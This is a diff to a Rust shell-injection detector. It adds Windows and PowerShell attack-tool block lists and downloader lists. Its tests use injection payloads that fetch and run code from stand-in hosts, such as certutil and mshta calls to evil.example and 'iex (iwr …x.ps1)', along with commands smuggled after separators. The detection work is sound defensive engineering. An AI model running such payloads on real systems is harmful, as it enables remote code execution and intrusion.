@@ -6,6 +6,10 @@
 //! high is a command word in a position a shell would execute it (after `;`, `|`, `&`,
 //! a newline, a backtick or `$(`) together with shell-shaped arguments (`-x` flags,
 //! paths, `$variables`, redirections).
+//!
+//! `cmd.exe` and PowerShell take the same separators (`&`, `|`, `&&`, `;` in PowerShell),
+//! so Windows tools are recognised the same way, with Windows arguments (`/flag`,
+//! `c:\path`).
 
 use std::collections::HashSet;
 
@@ -17,7 +21,89 @@ const DANGEROUS: &[&str] = &[
     "netcat", "socat", "telnet", "curl", "wget", "lynx", "ftp", "tftp", "python", "perl", "ruby",
     "php", "lua", "node", "irb", "chmod", "chown", "rm", "mkfifo", "base64", "xxd", "gcc", "cc",
     "c89", "c99", "awk", "gawk", "nawk", "mawk", "nohup", "crontab", "sudo", "su", "eval", "exec",
-    "dd", "nmap", "ssh", "scp",
+    "dd", "nmap", "ssh", "scp", "cmd", "pwsh", "cscript", "wscript", "mshta", "certutil",
+    "regsvr32", "rundll32", "wmic", "msiexec", "iex", "iwr", "irm",
+];
+
+/// The same for Windows names too long for the list above.
+const DANGEROUS_WINDOWS: &[&str] = &[
+    "powershell",
+    "bitsadmin",
+    "invoke-expression",
+    "invoke-webrequest",
+    "invoke-restmethod",
+];
+
+/// Windows commands and PowerShell aliases that attackers run: the system tools of
+/// "living off the land" and of Active Directory, script hosts, downloaders. Only names
+/// that are not English words (`type`, `start` and `copy` are left out).
+const WINDOWS: &[&str] = &[
+    "cmd", "pwsh", "cscript", "wscript", "mshta", "certutil", "regsvr32", "rundll32", "wmic",
+    "msiexec", "regedit", "netsh", "schtasks", "tasklist", "taskkill", "ntdsutil", "vssadmin",
+    "wevtutil", "bcdedit", "bcdboot", "dsquery", "dsget", "dsadd", "dsmod", "dsmove", "dsrm",
+    "dsacls", "dsmgmt", "csvde", "ldifde", "nltest", "regasm", "regsvcs", "msbuild", "forfiles",
+    "findstr", "icacls", "cacls", "takeown", "qwinsta", "quser", "esentutl", "makecab", "extrac32",
+    "cmstp", "odbcconf", "pcalua", "reagentc", "iex", "iwr", "irm", "iwmi", "gwmi", "icm", "saps",
+    "sajb",
+];
+
+/// The same for longer names: tools, and the PowerShell cmdlets attackers call.
+const WINDOWS_LONG: &[&str] = &[
+    "powershell",
+    "bitsadmin",
+    "systeminfo",
+    "installutil",
+    "diskshadow",
+    "mavinject",
+    "invoke-expression",
+    "invoke-webrequest",
+    "invoke-restmethod",
+    "invoke-command",
+    "invoke-item",
+    "invoke-wmimethod",
+    "invoke-cimmethod",
+    "start-process",
+    "start-bitstransfer",
+    "start-job",
+    "new-object",
+    "remove-item",
+    "set-content",
+    "add-content",
+    "get-content",
+    "out-file",
+    "set-executionpolicy",
+    "set-mppreference",
+    "add-mppreference",
+    "get-wmiobject",
+    "get-ciminstance",
+    "new-service",
+    "set-itemproperty",
+    "new-itemproperty",
+    "register-scheduledtask",
+    "import-module",
+    "expand-archive",
+    "copy-item",
+    "stop-process",
+];
+
+/// Commands that fetch what a URL argument names (so the URL is the shell-shaped
+/// argument: `;curl http://…`, `& mshta http://…`).
+const DOWNLOADERS: &[&str] = &[
+    "curl",
+    "wget",
+    "lynx",
+    "ftp",
+    "tftp",
+    "mshta",
+    "certutil",
+    "bitsadmin",
+    "regsvr32",
+    "msiexec",
+    "iwr",
+    "irm",
+    "invoke-webrequest",
+    "invoke-restmethod",
+    "start-bitstransfer",
 ];
 
 /// Extra command names not in the CRS list.
@@ -117,10 +203,13 @@ impl Shell {
         // dangerous names first: `/???/??` may run `sh` as well as `id`
         let mut sorted: Vec<String> = commands.iter().cloned().collect();
         sorted.sort_by_key(|c| (!DANGEROUS.contains(&c.as_str()), c.clone()));
+        // Windows names are commands too, but not in the Unix directories wildcards
+        // resolve in
+        commands.extend(WINDOWS.iter().chain(WINDOWS_LONG).map(|s| s.to_string()));
         Self {
             commands,
             sorted,
-            dangerous: DANGEROUS.iter().copied().collect(),
+            dangerous: DANGEROUS.iter().chain(DANGEROUS_WINDOWS).copied().collect(),
             ifs: Regex::new(r"\$\{ifs[^}]*\}|\$ifs\b").unwrap(),
             // {cat,/etc/passwd} → cat /etc/passwd · {l,-lh}s → ls -lhs (with the word's
             // prefix and suffix, as Bash expands it)
@@ -303,7 +392,7 @@ impl Shell {
     /// The command name `word` runs, if it runs one of the known commands: its last path
     /// component, without a version (`python3.10`).
     fn command_name(&self, word: &str) -> Option<String> {
-        let base = word.rsplit('/').next().unwrap_or(word);
+        let base = executable(word.rsplit('/').next().unwrap_or(word));
         if self.commands.contains(base) {
             return Some(base.to_string());
         }
@@ -511,8 +600,8 @@ impl Shell {
                 after_empty = true;
             }
         }
-        // /usr/bin/id → id, python3.10 → python
-        let base = word.rsplit('/').next().unwrap_or(word);
+        // /usr/bin/id → id, python3.10 → python, certutil.exe → certutil
+        let base = executable(word.rsplit('/').next().unwrap_or(word));
         let name = base.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
         let name = if self.commands.contains(base) {
             base
@@ -552,6 +641,14 @@ impl Shell {
                 || a.contains("/etc/")
                 || a.contains("/tmp/")
                 || a.contains("/var/")
+                // a Windows drive path (its backslashes are gone: `c:windows`)
+                || (a.as_bytes().get(1) == Some(&b':')
+                    && a.as_bytes()[0].is_ascii_alphabetic()
+                    && a.len() > 2
+                    && (WINDOWS.contains(&name.as_str()) || WINDOWS_LONG.contains(&name.as_str())))
+                // what a downloader fetches
+                || (DOWNLOADERS.contains(&name.as_str())
+                    && ["http://", "https://", "ftp://"].iter().any(|s| a.starts_with(s)))
         }) || segment.contains('>')
             || segment.contains("&&");
         Some(Command {
@@ -591,6 +688,15 @@ impl Shell {
             .find(|c| glob_match(name, c))
             .map(String::as_str)
     }
+}
+
+/// A Windows program's name without its extension (`certutil.exe` → `certutil`).
+fn executable(name: &str) -> &str {
+    [".exe", ".com"]
+        .iter()
+        .find_map(|e| name.strip_suffix(e))
+        .filter(|n| !n.is_empty())
+        .unwrap_or(name)
 }
 
 /// `s` with `name` replaced by `with` where it is a command word: at the start or after a
@@ -815,6 +921,39 @@ mod tests {
             "if x<y and y>z then x<z",
             "issue #42; see the bug",
             "a<b, b<c: so a<c",
+        ] {
+            assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
+        }
+    }
+
+    #[test]
+    fn windows_and_powershell_commands_score_high() {
+        let s = Shell::new();
+        for v in [
+            "image.jpg&bcdboot /r file.txt",
+            "image.jpg&bcdboot < file.txt",
+            "x; regedit /e c:\\ads\\file.txt hkey_current_user\\key",
+            "x; certutil -urlcache -f http://evil.example/payload.exe",
+            "x; mshta http://evil.example",
+            "x&ldifde.exe -f out.ldf",
+            "x&d\"s\"acls",
+            ";iwr http://example.com/path/file.ps1",
+            ";iwmi -class win32_process -name create -argumentlist cmd",
+            ";iex (iwr http://10.0.10.10:8000/x.ps1)",
+            "x|powershell -enc abc",
+            "x&cmd.exe /c whoami",
+        ] {
+            assert!(score(&s, v) >= 7.0, "{v}: {:?}", s.scan(v));
+        }
+        for v in [
+            "use certutil to check a certificate",
+            "hello; please type your name",
+            "a & b; start the day",
+            "invoke-webrequest is the powershell curl",
+            "see https://example.com; curl is nice",
+            "notes; read https://example.com/post for more",
+            "re: hello; fw: report",
+            "c:\\windows\\system32 is the system folder",
         ] {
             assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
         }
